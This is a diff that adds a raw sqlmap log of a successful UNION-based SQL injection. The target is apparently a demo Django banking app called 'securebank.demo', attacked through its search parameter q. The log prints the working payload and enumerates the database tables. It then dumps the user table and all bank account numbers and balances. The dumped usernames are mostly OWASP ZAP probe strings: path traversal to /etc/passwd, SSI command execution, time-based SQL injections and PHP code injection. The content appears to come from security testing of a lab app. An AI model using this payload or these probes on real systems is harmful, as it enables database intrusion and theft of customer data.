@@ -1,0 +1,291 @@
+sqlmap identified the following injection point(s) with a total of 70 HTTP(s) requests:
+---
+Parameter: q (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 6 columns (custom)
+    Payload: q=rent' UNION ALL SELECT NULL,CHAR(113,98,112,107,113)||CHAR(110,120,82,81,82,82,71,111,121,86,114,110,122,85,68,108,98,66,97,75,72,120,122,88,112,110,76,110,68,103,77,116,120,112,75,109,98,116,112,99)||CHAR(113,112,118,118,113),NULL,NULL,NULL,NULL-- eIfZ
+---
+back-end DBMS: SQLite
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 6 columns (custom)
+    Payload: q=rent' UNION ALL SELECT NULL,CHAR(113,98,112,107,113)||CHAR(110,120,82,81,82,82,71,111,121,86,114,110,122,85,68,108,98,66,97,75,72,120,122,88,112,110,76,110,68,103,77,116,120,112,75,109,98,116,112,99)||CHAR(113,112,118,118,113),NULL,NULL,NULL,NULL-- eIfZ
+---
+back-end DBMS: SQLite
+<current>
+[15 tables]
++--------------------------------+
+| accounts_user                  |
+| accounts_user_groups           |
+| accounts_user_user_permissions |
+| auth_group                     |
+| auth_group_permissions         |
+| auth_permission                |
+| banking_auditlog               |
+| banking_bankaccount            |
+| banking_loginattempt           |
+| banking_transaction            |
+| django_admin_log               |
+| django_content_type            |
+| django_migrations              |
+| django_session                 |
+| sqlite_sequence                |
++--------------------------------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 6 columns (custom)
+    Payload: q=rent' UNION ALL SELECT NULL,CHAR(113,98,112,107,113)||CHAR(110,120,82,81,82,82,71,111,121,86,114,110,122,85,68,108,98,66,97,75,72,120,122,88,112,110,76,110,68,103,77,116,120,112,75,109,98,116,112,99)||CHAR(113,112,118,118,113),NULL,NULL,NULL,NULL-- eIfZ
+---
+back-end DBMS: SQLite
+Database: <current>
+Table: accounts_user
+[112 entries]
++-----+------------------------------------------------------------------------------------------------------------------------------------------------------------------------+-----------------------+----------+
+| id  | username                                                                                                                                                               | email                 | is_staff |
++-----+------------------------------------------------------------------------------------------------------------------------------------------------------------------------+-----------------------+----------+
+| 1   | admin                                                                                                                                                                  | admin@securebank.demo | 1        |
+| 2   | omar                                                                                                                                                                   | zaproxy@example.com   | 0        |
+| 3   | sara                                                                                                                                                                   | sara@example.com      | 0        |
+| 4   | karim                                                                                                                                                                  | karim@example.com     | 0        |
+| 5   | ZAP                                                                                                                                                                    | zaproxy@example.com   | 0        |
+| 6   | c:/Windows/system.ini                                                                                                                                                  | zaproxy@example.com   | 0        |
+| 7   | ../../../../../../../../../../../../../../../../Windows/system.ini                                                                                                     | zaproxy@example.com   | 0        |
+| 8   | c:\\Windows\\system.ini                                                                                                                                                | zaproxy@example.com   | 0        |
+| 9   | ..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\..\\Windows\\system.ini                                                                                    | zaproxy@example.com   | 0        |
+| 10  | /etc/passwd                                                                                                                                                            | zaproxy@example.com   | 0        |
+| 11  | ../../../../../../../../../../../../../../../../etc/passwd                                                                                                             | zaproxy@example.com   | 0        |
+| 12  | /                                                                                                                                                                      | zaproxy@example.com   | 0        |
+| 13  | ../../../../../../../../../../../../../../../../                                                                                                                       | zaproxy@example.com   | 0        |
+| 14  | c:/                                                                                                                                                                    | zaproxy@example.com   | 0        |
+| 15  | c:\\                                                                                                                                                                   | zaproxy@example.com   | 0        |
+| 16  | WEB-INF/web.xml                                                                                                                                                        | zaproxy@example.com   | 0        |
+| 17  | WEB-INF\\web.xml                                                                                                                                                       | zaproxy@example.com   | 0        |
+| 18  | /WEB-INF/web.xml                                                                                                                                                       | zaproxy@example.com   | 0        |
+| 19  | \\WEB-INF\\web.xml                                                                                                                                                     | zaproxy@example.com   | 0        |
+| 20  | thishouldnotexistandhopefullyitwillnot                                                                                                                                 | zaproxy@example.com   | 0        |
+| 21  | http://www.google.com/                                                                                                                                                 | zaproxy@example.com   | 0        |
+| 22  | http://www.google.com:80/                                                                                                                                              | zaproxy@example.com   | 0        |
+| 23  | http://www.google.com                                                                                                                                                  | zaproxy@example.com   | 0        |
+| 24  | http://www.google.com/search?q=ZAP                                                                                                                                     | zaproxy@example.com   | 0        |
+| 25  | http://www.google.com:80/search?q=ZAP                                                                                                                                  | zaproxy@example.com   | 0        |
+| 26  | www.google.com/                                                                                                                                                        | zaproxy@example.com   | 0        |
+| 27  | www.google.com:80/                                                                                                                                                     | zaproxy@example.com   | 0        |
+| 28  | www.google.com                                                                                                                                                         | zaproxy@example.com   | 0        |
+| 29  | www.google.com/search?q=ZAP                                                                                                                                            | zaproxy@example.com   | 0        |
+| 30  | www.google.com:80/search?q=ZAP                                                                                                                                         | zaproxy@example.com   | 0        |
+| 31  | 4423228782095480602.owasp.org                                                                                                                                          | zaproxy@example.com   | 0        |
+| 32  | https://4423228782095480602.owasp.org                                                                                                                                  | zaproxy@example.com   | 0        |
+| 33  | https://4423228782095480602.owasp.org                                                                                                                                  | zaproxy@example.com   | 0        |
+| 34  | 5;URL='https://4423228782095480602.owasp.org'                                                                                                                          | zaproxy@example.com   | 0        |
+| 35  | URL='http://4423228782095480602.owasp.org'                                                                                                                             | zaproxy@example.com   | 0        |
+| 36  | https://4423228782095480602.owasp.org/?ZAP                                                                                                                             | zaproxy@example.com   | 0        |
+| 37  | 5;URL='https://4423228782095480602.owasp.org/?ZAP'                                                                                                                     | zaproxy@example.com   | 0        |
+| 38  | https://\\4423228782095480602.owasp.org                                                                                                                                | zaproxy@example.com   | 0        |
+| 39  | http://\\4423228782095480602.owasp.org                                                                                                                                 | zaproxy@example.com   | 0        |
+| 40  | <!--#EXEC cmd="ls /"-->                                                                                                                                                | zaproxy@example.com   | 0        |
+| 41  | "><!--#EXEC cmd="ls /"--><                                                                                                                                             | zaproxy@example.com   | 0        |
+| 42  | <!--#EXEC cmd="dir \\"-->                                                                                                                                              | zaproxy@example.com   | 0        |
+| 43  | "><!--#EXEC cmd="dir \\"--><                                                                                                                                           | zaproxy@example.com   | 0        |
+| 44  | 0W45pz4p                                                                                                                                                               | zaproxy@example.com   | 0        |
+| 45  | zApPX11sS                                                                                                                                                              | zaproxy@example.com   | 0        |
+| 46  | '                                                                                                                                                                      | zaproxy@example.com   | 0        |
+| 47  | ZAP'                                                                                                                                                                   | zaproxy@example.com   | 0        |
+| 48  | "                                                                                                                                                                      | zaproxy@example.com   | 0        |
+| 49  | ZAP"                                                                                                                                                                   | zaproxy@example.com   | 0        |
+| 50  | ;                                                                                                                                                                      | zaproxy@example.com   | 0        |
+| 51  | ZAP;                                                                                                                                                                   | zaproxy@example.com   | 0        |
+| 52  | '(                                                                                                                                                                     | zaproxy@example.com   | 0        |
+| 53  | ZAP'(                                                                                                                                                                  | zaproxy@example.com   | 0        |
+| 54  | ZAP AND 1=1 --                                                                                                                                                         | zaproxy@example.com   | 0        |
+| 55  | ZAP' AND '1'='1' --                                                                                                                                                    | zaproxy@example.com   | 0        |
+| 56  | ZAP" AND "1"="1" --                                                                                                                                                    | zaproxy@example.com   | 0        |
+| 57  | ZAP AND 1=1                                                                                                                                                            | zaproxy@example.com   | 0        |
+| 58  | ZAP' AND '1'='1                                                                                                                                                        | zaproxy@example.com   | 0        |
+| 59  | ZAP" AND "1"="1                                                                                                                                                        | zaproxy@example.com   | 0        |
+| 60  | ZAP UNION ALL select NULL --                                                                                                                                           | zaproxy@example.com   | 0        |
+| 61  | ZAP' UNION ALL select NULL --                                                                                                                                          | zaproxy@example.com   | 0        |
+| 62  | ZAP" UNION ALL select NULL --                                                                                                                                          | zaproxy@example.com   | 0        |
+| 63  | ZAP) UNION ALL select NULL --                                                                                                                                          | zaproxy@example.com   | 0        |
+| 64  | ZAP') UNION ALL select NULL --                                                                                                                                         | zaproxy@example.com   | 0        |
+| 65  | ZAP / sleep(15)                                                                                                                                                        | zaproxy@example.com   | 0        |
+| 66  | ZAP' / sleep(15) / '                                                                                                                                                   | zaproxy@example.com   | 0        |
+| 67  | ZAP" / sleep(15) / "                                                                                                                                                   | zaproxy@example.com   | 0        |
+| 68  | ZAP and 0 in (select sleep(15) ) --                                                                                                                                    | zaproxy@example.com   | 0        |
+| 69  | ZAP' and 0 in (select sleep(15) ) --                                                                                                                                   | zaproxy@example.com   | 0        |
+| 70  | ZAP" and 0 in (select sleep(15) ) --                                                                                                                                   | zaproxy@example.com   | 0        |
+| 71  | ZAP where 0 in (select sleep(15) ) --                                                                                                                                  | zaproxy@example.com   | 0        |
+| 72  | ZAP' where 0 in (select sleep(15) ) --                                                                                                                                 | zaproxy@example.com   | 0        |
+| 73  | ZAP" where 0 in (select sleep(15) ) --                                                                                                                                 | zaproxy@example.com   | 0        |
+| 74  | ZAP or 0 in (select sleep(15) ) --                                                                                                                                     | zaproxy@example.com   | 0        |
+| 75  | ; select "java.lang.Thread.sleep"(15000) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME' --                  | zaproxy@example.com   | 0        |
+| 76  | '; select "java.lang.Thread.sleep"(15000) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME' --                 | zaproxy@example.com   | 0        |
+| 77  | "; select "java.lang.Thread.sleep"(15000) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME' --                 | zaproxy@example.com   | 0        |
+| 78  | ); select "java.lang.Thread.sleep"(15000) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME' --                 | zaproxy@example.com   | 0        |
+| 79  | "java.lang.Thread.sleep"(15000)                                                                                                                                        | zaproxy@example.com   | 0        |
+| 80  | ZAP / "java.lang.Thread.sleep"(15000)                                                                                                                                  | zaproxy@example.com   | 0        |
+| 81  | ZAP' / "java.lang.Thread.sleep"(15000) / '                                                                                                                             | zaproxy@example.com   | 0        |
+| 82  | ZAP" / "java.lang.Thread.sleep"(15000) / "                                                                                                                             | zaproxy@example.com   | 0        |
+| 83  | ZAP and exists ( select "java.lang.Thread.sleep"(15000) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME') --  | zaproxy@example.com   | 0        |
+| 84  | ZAP' and exists ( select "java.lang.Thread.sleep"(15000) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME') -- | zaproxy@example.com   | 0        |
+| 85  | (DBMS_SESSION.SLEEP(15))                                                                                                                                               | zaproxy@example.com   | 0        |
+| 86  | ZAP / (DBMS_SESSION.SLEEP(15))                                                                                                                                         | zaproxy@example.com   | 0        |
+| 87  | ZAP' / (DBMS_SESSION.SLEEP(15)) / '                                                                                                                                    | zaproxy@example.com   | 0        |
+| 88  | ZAP" / (DBMS_SESSION.SLEEP(15)) / "                                                                                                                                    | zaproxy@example.com   | 0        |
+| 89  | ZAP and exists (DBMS_SESSION.SLEEP(15)) --                                                                                                                             | zaproxy@example.com   | 0        |
+| 90  | case when cast(pg_sleep(15.0) as varchar) > '' then 0 else 1 end                                                                                                       | zaproxy@example.com   | 0        |
+| 91  | case when cast(pg_sleep(15.0) as varchar) > '' then 0 else 1 end --                                                                                                    | zaproxy@example.com   | 0        |
+| 92  | 'case when cast(pg_sleep(15.0) as varchar) > '' then 0 else 1 end --                                                                                                   | zaproxy@example.com   | 0        |
+| 93  | "case when cast(pg_sleep(15.0) as varchar) > '' then 0 else 1 end --                                                                                                   | zaproxy@example.com   | 0        |
+| 94  | ZAP / case when cast(pg_sleep(15.0) as varchar) > '' then 0 else 1 end                                                                                                 | zaproxy@example.com   | 0        |
+| 95  | ZAP WAITFOR DELAY '0:0:15' --                                                                                                                                          | zaproxy@example.com   | 0        |
+| 96  | ZAP' WAITFOR DELAY '0:0:15' --                                                                                                                                         | zaproxy@example.com   | 0        |
+| 97  | ZAP" WAITFOR DELAY '0:0:15' --                                                                                                                                         | zaproxy@example.com   | 0        |
+| 98  | ZAP) WAITFOR DELAY '0:0:15' --                                                                                                                                         | zaproxy@example.com   | 0        |
+| 99  | ZAP) ' WAITFOR DELAY '0:0:15' --                                                                                                                                       | zaproxy@example.com   | 0        |
+| 100 | ZAP) " WAITFOR DELAY '0:0:15' --                                                                                                                                       | zaproxy@example.com   | 0        |
+| 101 | ZAP)) WAITFOR DELAY '0:0:15' --                                                                                                                                        | zaproxy@example.com   | 0        |
+| 102 | ZAP)) ' WAITFOR DELAY '0:0:15' --                                                                                                                                      | zaproxy@example.com   | 0        |
+| 103 | ZAP)) " WAITFOR DELAY '0:0:15' --                                                                                                                                      | zaproxy@example.com   | 0        |
+| 104 | ZAP) WAITFOR DELAY '0:0:15' (                                                                                                                                          | zaproxy@example.com   | 0        |
+| 105 | ";print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110));$var="                                                                         | zaproxy@example.com   | 0        |
+| 106 | ';print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110));$var='                                                                         | zaproxy@example.com   | 0        |
+| 107 | ${@print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110))}                                                                              | zaproxy@example.com   | 0        |
+| 108 | ${@print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110))}\\                                                                            | zaproxy@example.com   | 0        |
+| 109 | ;print(chr(122).chr(97).chr(112).chr(95).chr(116).chr(111).chr(107).chr(101).chr(110));                                                                                | zaproxy@example.com   | 0        |
+| 110 | "+response.write(89,492*745,195)+"                                                                                                                                     | zaproxy@example.com   | 0        |
+| 111 | +response.write({0}*{1})+                                                                                                                                              | zaproxy@example.com   | 0        |
+| 112 | response.write(89,492*745,195)                                                                                                                                         | zaproxy@example.com   | 0        |
++-----+------------------------------------------------------------------------------------------------------------------------------------------------------------------------+-----------------------+----------+
+
+sqlmap resumed the following injection point(s) from stored session:
+---
+Parameter: q (GET)
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 6 columns (custom)
+    Payload: q=rent' UNION ALL SELECT NULL,CHAR(113,98,112,107,113)||CHAR(110,120,82,81,82,82,71,111,121,86,114,110,122,85,68,108,98,66,97,75,72,120,122,88,112,110,76,110,68,103,77,116,120,112,75,109,98,116,112,99)||CHAR(113,112,118,118,113),NULL,NULL,NULL,NULL-- eIfZ
+---
+back-end DBMS: SQLite
+Database: <current>
+Table: banking_bankaccount
+[111 entries]
++-----+----------------+---------+---------+
+| id  | account_number | user_id | balance |
++-----+----------------+---------+---------+
+| 1   | 1000000002     | 2       | 11271.5 |
+| 2   | 1000000003     | 3       | 9030    |
+| 3   | 1000000004     | 4       | 3295.5  |
+| 4   | 1000000005     | 5       | 5000    |
+| 5   | 1000000006     | 6       | 5000    |
+| 6   | 1000000007     | 7       | 5000    |
+| 7   | 1000000008     | 8       | 5000    |
+| 8   | 1000000009     | 9       | 5000    |
+| 9   | 1000000010     | 10      | 5000    |
+| 10  | 1000000011     | 11      | 5000    |
+| 11  | 1000000012     | 12      | 5000    |
+| 12  | 1000000013     | 13      | 5000    |
+| 13  | 1000000014     | 14      | 5000    |
+| 14  | 1000000015     | 15      | 5000    |
+| 15  | 1000000016     | 16      | 5000    |
+| 16  | 1000000017     | 17      | 5000    |
+| 17  | 1000000018     | 18      | 5000    |
+| 18  | 1000000019     | 19      | 5000    |
+| 19  | 1000000020     | 20      | 5000    |
+| 20  | 1000000021     | 21      | 5000    |
+| 21  | 1000000022     | 22      | 5000    |
+| 22  | 1000000023     | 23      | 5000    |
+| 23  | 1000000024     | 24      | 5000    |
+| 24  | 1000000025     | 25      | 5000    |
+| 25  | 1000000026     | 26      | 5000    |
+| 26  | 1000000027     | 27      | 5000    |
+| 27  | 1000000028     | 28      | 5000    |
+| 28  | 1000000029     | 29      | 5000    |
+| 29  | 1000000030     | 30      | 5000    |
+| 30  | 1000000031     | 31      | 5000    |
+| 31  | 1000000032     | 32      | 5000    |
+| 32  | 1000000033     | 33      | 5000    |
+| 33  | 1000000034     | 34      | 5000    |
+| 34  | 1000000035     | 35      | 5000    |
+| 35  | 1000000036     | 36      | 5000    |
+| 36  | 1000000037     | 37      | 5000    |
+| 37  | 1000000038     | 38      | 5000    |
+| 38  | 1000000039     | 39      | 5000    |
+| 39  | 1000000040     | 40      | 5000    |
+| 40  | 1000000041     | 41      | 5000    |
+| 41  | 1000000042     | 42      | 5000    |
+| 42  | 1000000043     | 43      | 5000    |
+| 43  | 1000000044     | 44      | 5000    |
+| 44  | 1000000045     | 45      | 5000    |
+| 45  | 1000000046     | 46      | 5000    |
+| 46  | 1000000047     | 47      | 5000    |
+| 47  | 1000000048     | 48      | 5000    |
+| 48  | 1000000049     | 49      | 5000    |
+| 49  | 1000000050     | 50      | 5000    |
+| 50  | 1000000051     | 51      | 5000    |
+| 51  | 1000000052     | 52      | 5000    |
+| 52  | 1000000053     | 53      | 5000    |
+| 53  | 1000000054     | 54      | 5000    |
+| 54  | 1000000055     | 55      | 5000    |
+| 55  | 1000000056     | 56      | 5000    |
+| 56  | 1000000057     | 57      | 5000    |
+| 57  | 1000000058     | 58      | 5000    |
+| 58  | 1000000059     | 59      | 5000    |
+| 59  | 1000000060     | 60      | 5000    |
+| 60  | 1000000061     | 61      | 5000    |
+| 61  | 1000000062     | 62      | 5000    |
+| 62  | 1000000063     | 63      | 5000    |
+| 63  | 1000000064     | 64      | 5000    |
+| 64  | 1000000065     | 65      | 5000    |
+| 65  | 1000000066     | 66      | 5000    |
+| 66  | 1000000067     | 67      | 5000    |
+| 67  | 1000000068     | 68      | 5000    |
+| 68  | 1000000069     | 69      | 5000    |
+| 69  | 1000000070     | 70      | 5000    |
+| 70  | 1000000071     | 71      | 5000    |
+| 71  | 1000000072     | 72      | 5000    |
+| 72  | 1000000073     | 73      | 5000    |
+| 73  | 1000000074     | 74      | 5000    |
+| 74  | 1000000075     | 75      | 5000    |
+| 75  | 1000000076     | 76      | 5000    |
+| 76  | 1000000077     | 77      | 5000    |
+| 77  | 1000000078     | 78      | 5000    |
+| 78  | 1000000079     | 79      | 5000    |
+| 79  | 1000000080     | 80      | 5000    |
+| 80  | 1000000081     | 81      | 5000    |
+| 81  | 1000000082     | 82      | 5000    |
+| 82  | 1000000083     | 83      | 5000    |
+| 83  | 1000000084     | 84      | 5000    |
+| 84  | 1000000085     | 85      | 5000    |
+| 85  | 1000000086     | 86      | 5000    |
+| 86  | 1000000087     | 87      | 5000    |
+| 87  | 1000000088     | 88      | 5000    |
+| 88  | 1000000089     | 89      | 5000    |
+| 89  | 1000000090     | 90      | 5000    |
+| 90  | 1000000091     | 91      | 5000    |
+| 91  | 1000000092     | 92      | 5000    |
+| 92  | 1000000093     | 93      | 5000    |
+| 93  | 1000000094     | 94      | 5000    |
+| 94  | 1000000095     | 95      | 5000    |
+| 95  | 1000000096     | 96      | 5000    |
+| 96  | 1000000097     | 97      | 5000    |
+| 97  | 1000000098     | 98      | 5000    |
+| 98  | 1000000099     | 99      | 5000    |
+| 99  | 1000000100     | 100     | 5000    |
+| 100 | 1000000101     | 101     | 5000    |
+| 101 | 1000000102     | 102     | 5000    |
+| 102 | 1000000103     | 103     | 5000    |
+| 103 | 1000000104     | 104     | 5000    |
+| 104 | 1000000105     | 105     | 5000    |
+| 105 | 1000000106     | 106     | 5000    |
+| 106 | 1000000107     | 107     | 5000    |
+| 107 | 1000000108     | 108     | 5000    |
+| 108 | 1000000109     | 109     | 5000    |
+| 109 | 1000000110     | 110     | 5000    |
+| 110 | 1000000111     | 111     | 5000    |
+| 111 | 1000000112     | 112     | 5000    |
++-----+----------------+---------+---------+
+
